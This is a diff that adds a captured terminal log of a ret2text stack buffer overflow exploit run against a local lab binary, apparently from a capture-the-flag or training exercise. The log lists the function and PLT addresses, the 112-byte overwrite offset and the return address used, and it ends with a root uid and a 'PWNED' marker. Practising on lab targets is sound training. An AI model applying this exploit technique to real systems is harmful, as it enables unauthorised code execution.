@@ -1,0 +1,20 @@
+$ cd basic/ret2text && AUTO=1 python3 exploit.py
+# returncode=0
+
+[*] secure() = 0x80485fd, system@plt = 0x8048490
+[*] 覆盖偏移 = 112 (0x70)
+[*] 返回地址 -> 0x804863a
+[x] Starting local process '/lab/targets/ret2text'
+[+] Starting local process '/lab/targets/ret2text': pid 207
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 33B
+[x] Receiving all data: 72B
+[x] Receiving all data: 87B
+[x] Receiving all data: 154B
+[*] Process '/lab/targets/ret2text' stopped with exit code -11 (SIGSEGV) (pid 207)
+[+] Receiving all data: Done (154B)
+Maybe I will tell you next time !uid=0(root) gid=0(root) groups=0(root)
+PWNED_ret2text
+qemu: uncaught target signal 11 (Segmentation fault) - core dumped
+
